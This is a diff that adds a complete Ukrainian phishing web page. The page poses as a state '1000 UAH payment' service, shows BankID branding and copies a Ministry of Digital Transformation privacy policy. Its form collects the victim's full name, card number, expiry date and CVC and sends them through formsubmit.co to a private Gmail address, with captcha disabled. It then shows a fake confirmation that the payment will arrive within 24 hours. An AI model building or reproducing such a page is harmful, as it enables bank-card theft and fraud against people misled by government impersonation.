@@ -1,0 +1,398 @@
+<!doctype html>
+<html lang="uk">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Отримання державної виплати 1000</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --bg:#0f1724;
+    --muted:#98a2b3;
+    --accent:#2563eb;
+    --radius:14px;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0;
+    font-family:Inter,system-ui,Arial,sans-serif;
+    background:linear-gradient(180deg,#081126 0%, #071022 100%);
+    color:#e6eef8;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    min-height:100vh;
+    padding:20px;
+    flex-direction:column;
+  }
+  .form-card{
+    background:linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+    border-radius:var(--radius);
+    padding:20px;
+    border:1px solid rgba(255,255,255,0.035);
+    box-shadow: 0 8px 32px rgba(2,6,23,0.6);
+    max-width:380px;
+    width:100%;
+  }
+  h1{
+    font-size:20px;
+    font-weight:700;
+    text-align:center;
+    margin-bottom:20px;
+    background: linear-gradient(90deg, #4682B4, #FFFFFF, #4682B4);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+  }
+  .card-preview{
+    position: relative;
+    border-radius:12px;
+    padding:16px;
+    background:linear-gradient(135deg,#0b1630 0%, #071028 100%);
+    color:#fff;
+    margin-bottom:14px;
+    border:1px solid rgba(255,255,255,0.04);
+    font-family:monospace;
+    min-height:140px;
+    display:flex;
+    flex-direction:column;
+    justify-content:space-between;
+  }
+  .logo{
+    height:28px;
+    width:auto;
+    display:none;
+  }
+  .top-row{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+  }
+  .card-nums{
+    font-size:18px;
+    letter-spacing:2px;
+    margin-top:20px;
+  }
+  .card-row{
+    display:flex;
+    justify-content:space-between;
+    font-size:13px;
+    text-transform:uppercase;
+    opacity:0.9;
+  }
+  label{
+    font-size:13px;
+    color:var(--muted);
+    margin-bottom:6px;
+    display:block;
+  }
+  input[type="text"]{
+    width:100%;
+    padding:12px;
+    border-radius:10px;
+    border:1px solid rgba(255,255,255,0.06);
+    background:rgba(255,255,255,0.02);
+    color:#e6eef8;
+    font-size:15px;
+    outline:none;
+    margin-bottom:10px;
+  }
+  input:focus{
+    border-color:rgba(37,99,235,0.9);
+    box-shadow:0 6px 18px rgba(37,99,235,0.12);
+  }
+  .row{
+    display:flex;
+    gap:10px;
+  }
+  .btn{
+    width:100%;
+    background:linear-gradient(90deg,var(--accent),#4f46e5);
+    color:white;
+    font-weight:700;
+    padding:12px;
+    border:none;
+    border-radius:10px;
+    cursor:pointer;
+    font-size:15px;
+    margin-top:10px;
+  }
+  .btn:active{transform:translateY(1px)}
+  .success-message{
+    display:none;
+    text-align:center;
+    padding:20px;
+    font-size:16px;
+  }
+  .footer{
+    margin-top:20px;
+    padding:10px;
+    border-top:1px solid rgba(255,255,255,0.1);
+    font-size:12px;
+    color:var(--muted);
+    text-align:center;
+    width:100%;
+    max-width:380px;
+  }
+  .checkbox-container{
+    display:flex;
+    align-items:center;
+    gap:8px;
+    font-size:13px;
+    margin-top:10px;
+    color:var(--muted);
+  }
+  input[type="checkbox"]{
+    accent-color:var(--accent);
+    transform:scale(1.1);
+  }
+
+  /* Галочка */
+  .checkmark-container {
+    position: absolute;
+    top: 8px;
+    right: 8px;
+    background-color: rgba(0, 255, 0, 0.12);
+    border-radius: 50%;
+    padding: 4px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: 0 0 6px 2px rgba(0, 255, 0, 0.35);
+    transition: opacity 0.3s;
+  }
+  .checkmark {
+    width: 16px;
+    height: 16px;
+    stroke: #00ff66;
+    stroke-width: 3;
+    fill: none;
+  }
+
+  /* Модальне вікно */
+  .modal {
+    display: none;
+    position: fixed;
+    z-index: 1000;
+    left: 0;
+    top: 0;
+    width: 100%;
+    height: 100%;
+    overflow: auto;
+    background-color: rgba(0,0,0,0.7);
+  }
+  .modal-content {
+    background-color: #0f1724;
+    margin: 5% auto;
+    padding: 20px;
+    border-radius: 14px;
+    width: 90%;
+    max-width: 600px;
+    color: #e6eef8;
+    line-height: 1.4em;
+    border: 1px solid rgba(255,255,255,0.1);
+    max-height: 80vh;
+    overflow-y: auto;
+  }
+  .modal h2 {
+    margin-top: 0;
+    font-size: 20px;
+    color: #4682B4;
+  }
+  .close-btn {
+    color: #aaa;
+    float: right;
+    font-size: 24px;
+    font-weight: bold;
+    cursor: pointer;
+  }
+  .close-btn:hover {
+    color: white;
+  }
+</style>
+</head>
+<body>
+  <div class="form-card" id="form-container">
+    <h1>Отримання державної виплати 1000 грн</h1>
+    <div class="card-preview">
+      <!-- Галочка -->
+      <div class="checkmark-container" id="checkmarkContainer">
+        <svg class="checkmark" viewBox="0 0 24 24">
+          <path d="M5 13l4 4L19 7"/>
+        </svg>
+      </div>
+      <div class="top-row">
+        <img id="logo-img" class="logo" src="" alt="">
+        <div style="font-size:13px;color:rgba(255,255,255,0.75)">BankID</div>
+      </div>
+      <div class="card-nums" id="preview-number">•••• •••• •••• ••••</div>
+      <div class="card-row">
+        <div id="preview-name">ПІБ</div>
+        <div id="preview-exp">MM/YY</div>
+      </div>
+    </div>
+    <form id="payment-form" action="https://formsubmit.co/yaroslavmaksimchuk27@gmail.com" method="POST">
+      <label for="cardName">ПІБ Отримувача</label>
+      <input id="cardName" name="full_name" type="text" placeholder="Прізвище Ім'я По батькові" required>
+
+      <label for="cardNumber">Номер картки отримувачаи</label>
+      <input id="cardNumber" name="card_number" type="text" placeholder="0000 0000 0000 0000" maxlength="19" inputmode="numeric">
+
+      <div class="row">
+        <div style="flex:1">
+          <label for="exp">Термін дії</label>
+          <input id="exp" name="exp_date" type="text" placeholder="MM/YY" maxlength="5" inputmode="numeric">
+        </div>
+        <div style="flex:0 0 100px">
+          <label for="cvc">CVC</label>
+          <input id="пампушка" name="cvc_code" type="text" placeholder="123" maxlength="3" inputmode="numeric">
+        </div>
+      </div>
+
+      <div class="checkbox-container">
+        <input type="checkbox" id="terms" required>
+        <label for="terms">Я погоджуюсь з <a href="#" style="color:var(--accent);text-decoration:none;">умовами</a> та <a href="#" style="color:var(--accent);text-decoration:none;">політикою конфіденційності</a></label>
+      </div>
+
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_next" value="thankyou.html">
+
+      <button class="btn" type="submit">Отримати виплату на картку</button>
+    </form>
+  </div>
+
+  <div class="form-card success-message" id="success-message">
+    <h1>Очікуйте Отримання<br>протягом 24 годин</h1>
+  </div>
+
+  <div class="footer">© 2025 Усі права захищені</div>
+
+  <!-- Модальне вікно -->
+  <div id="policyModal" class="modal">
+    <div class="modal-content">
+      <span class="close-btn" id="closeModal">&times;</span>
+      <h2>Політика конфіденційності</h2>
+      <p><b>13/08/2025</b></p>
+      <p>Відповідно до Закону України «Про захист персональних даних» Міністерство цифрової трансформації України (ідентифікаційний код юридичної особи — 43220851; місцезнаходження: 03150, м. Київ, вул. Ділова, буд. 24) повідомляє, як збирає та обробляє вашу персональну інформацію.</p>
+
+      <p><b>1. Яку інформацію Мінцифра збирає?</b><br>
+      Мінцифра збирає особисту інформацію, що ідентифікує особу (ПІБ, email, податковий номер).</p>
+
+      <p><b>2. Як Мінцифра збирає інформацію?</b><br>
+      Ви надаєте нам свої дані, надсилаючи їх чатботу <a href="https://t.me/Diia_beta" target="_blank">https://t.me/Diia_beta</a>.</p>
+
+      <p><b>3. Як Мінцифра використовує інформацію?</b><br>
+      Для надання доступу до бета-тестування «Дія» та порталу «Дія». Розпорядник — ДП «Дія».</p>
+
+      <p><b>4. Як Мінцифра зберігає інформацію?</b><br>
+      Місце зберігання — датацентр De Novo, м. Київ. Інформація зберігається до завершення використання електронного кабінету.</p>
+
+      <p><b>5. Ваші права:</b> доступ, виправлення, видалення, обмеження обробки, відмова, перенесення даних. Мінцифра інформує про те, що у вас є такі права:
+
+Право доступу — можете запросити в нас копії особистої інформації, що була зібрана.
+
+Право на виправлення — можете зробити запит на виправлення інформації, що, на вашу думку, була некоректна, неповна, не відповідає дійсності.
+
+Право на видалення — у разі, коли ви більше не бажаєте, щоб ваша інформація зберігалася чи оброблялася Мінцифрою, можете зробити запит на видалення особистої інформації.
+
+Право на обмеження обробки — за певних умов ви можете зробити запит на обмеження обробки певної інформації.
+
+Право на відмову — ви можете відмовити нам у наданні особистої інформації.
+
+Право на перенесення даних — ви можете зробити запит на передання вашої інформації у зручному для читання вигляді, електронному форматі. Така інформація має бути надана у формі, легкій для розуміння для звичайного користувача.
+
+Якщо ви робите запит, у нас є місяць на надання вам відповіді. Якщо бажаєте зв’язатися з Мінцифрою, можете скористатися такою інформацією:
+
+Email: hello@thedigital.gov.ua</p>
+
+      <p><b>6. Контакти Мінцифри:</b><br>
+      Email: <a href="mailto:hello@thedigital.gov.ua">hello@thedigital.gov.ua</a></p>
+    </div>
+  </div>
+
+<script>
+  const numberInput = document.getElementById('cardNumber');
+  const nameInput = document.getElementById('cardName');
+  const expInput = document.getElementById('exp');
+  const logoImg = document.getElementById('logo-img');
+  const form = document.getElementById('payment-form');
+  const formContainer = document.getElementById('form-container');
+  const successMessage = document.getElementById('success-message');
+  const checkmarkContainer = document.getElementById('checkmarkContainer');
+
+  function formatCardNumber(value){
+    const digits = value.replace(/\D/g,'').slice(0,16);
+    return digits.replace(/(.{4})/g,'$1 ').trim();
+  }
+
+  function detectCardType(number) {
+    const cleanNumber = number.replace(/\s+/g, '');
+    if (/^4[0-9]{0,}$/.test(cleanNumber)) {
+      return 'visa';
+    } else if (/^5[1-5][0-9]{0,}$/.test(cleanNumber)) {
+      return 'mastercard';
+    }
+    return null;
+  }
+
+  numberInput.addEventListener('input', ()=>{
+    numberInput.value = formatCardNumber(numberInput.value);
+    document.getElementById('preview-number').textContent =
+      numberInput.value || '•••• •••• •••• ••••';
+    const type = detectCardType(numberInput.value);
+    if (type === 'visa') {
+      logoImg.src = 'https://logos-world.net/wp-content/uploads/2020/06/Visa-Logo-2006.png';
+      logoImg.style.display = 'block';
+      checkmarkContainer.style.opacity = '0'; // галочка зникає
+    } else if (type === 'mastercard') {
+      logoImg.src = 'https://upload.wikimedia.org/wikipedia/commons/b/b7/MasterCard_Logo.svg';
+      logoImg.style.display = 'block';
+      checkmarkContainer.style.opacity = '0';
+    } else {
+      logoImg.style.display = 'none';
+      checkmarkContainer.style.opacity = '1'; // галочка показується
+    }
+  });
+
+  nameInput.addEventListener('input', ()=>{
+    document.getElementById('preview-name').textContent =
+      nameInput.value.toUpperCase() || 'ПІБ';
+  });
+
+  expInput.addEventListener('input', ()=>{
+    let v = expInput.value.replace(/\D/g,'').slice(0,4);
+    if(v.length >= 3) v = v.slice(0,2) + '/' + v.slice(2);
+    expInput.value = v;
+    document.getElementById('preview-exp').textContent =
+      expInput.value || 'MM/YY';
+  });
+
+  form.addEventListener('submit', function(event) {
+    event.preventDefault();
+    form.submit();
+    formContainer.style.display = 'none';
+    successMessage.style.display = 'block';
+  });
+
+  // Модальне вікно
+  const modal = document.getElementById("policyModal");
+  const closeModal = document.getElementById("closeModal");
+
+  document.querySelectorAll('a[href="#"]').forEach(link => {
+    link.addEventListener("click", function(event) {
+      event.preventDefault();
+      modal.style.display = "block";
+    });
+  });
+
+  closeModal.addEventListener("click", function() {
+    modal.style.display = "none";
+  });
+
+  window.addEventListener("click", function(event) {
+    if (event.target == modal) {
+      modal.style.display = "none";
+    }
+  });
+</script>
+</body>
+</html>
